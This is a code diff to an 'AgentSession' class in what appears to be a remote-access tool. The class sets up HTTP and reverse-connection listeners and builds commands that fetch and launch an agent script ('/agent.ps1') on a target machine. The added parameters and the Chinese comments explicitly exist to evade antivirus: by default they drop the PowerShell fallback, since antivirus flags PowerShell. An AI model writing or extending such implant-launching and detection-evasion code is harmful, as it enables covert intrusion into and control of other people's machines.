@@ -20,12 +20,19 @@ class AgentSession(object):
 
     def __init__(self, bind="0.0.0.0", http_port=0, rev_port=0, exfil_port=0,
                  accept_timeout=120, on_log=None, on_agent=None,
-                 mode="powershell", interp="auto"):
+                 mode="powershell", interp="auto", py_exe="",
+                 ps_fallback=False):
         # exfil_port 已废弃：保留形参以兼容 cli.py 与 gui 的调用，传 0 即可
         # （回传 HTTP 端口没有任何目标端生产者，服务已删除）。
         self.bind = bind
         self.mode = mode if mode in ("powershell", "python") else "powershell"
         self.interp = interp or "auto"
+        # 目标机 python 的绝对路径（空 = 按解释器名走 PATH）
+        self.py_exe = (py_exe or "").strip()
+        # python 模式失败后是否回退 PowerShell。默认关：用户换 Python 模式
+        # 往往就是因为 powershell 被杀软拦（SysWOW64\WindowsPowerShell 弹窗），
+        # 兜底命令里带 powershell 等于把报毒点请回来，只能按需打开。
+        self.ps_fallback = bool(ps_fallback)
         self.script_path = "/agent.ps1"
         self.want_http = int(http_port or 0)
         self.want_rev = int(rev_port or 0)
@@ -96,7 +103,9 @@ class AgentSession(object):
         """按当前模式生成在目标机拉起 Agent 的命令行。"""
         if self.mode == "python":
             return build_py_cmd3(srv_ip, self.http_port, self.interp,
-                                 self.script_path, ps_path="/agent.ps1")
+                                 self.script_path,
+                                 ps_path="/agent.ps1" if self.ps_fallback else None,
+                                 exe=self.py_exe)
         return build_agent_cmd3(srv_ip, self.http_port, self.script_path)
 
     def _srv_log(self, text, tag="info"):
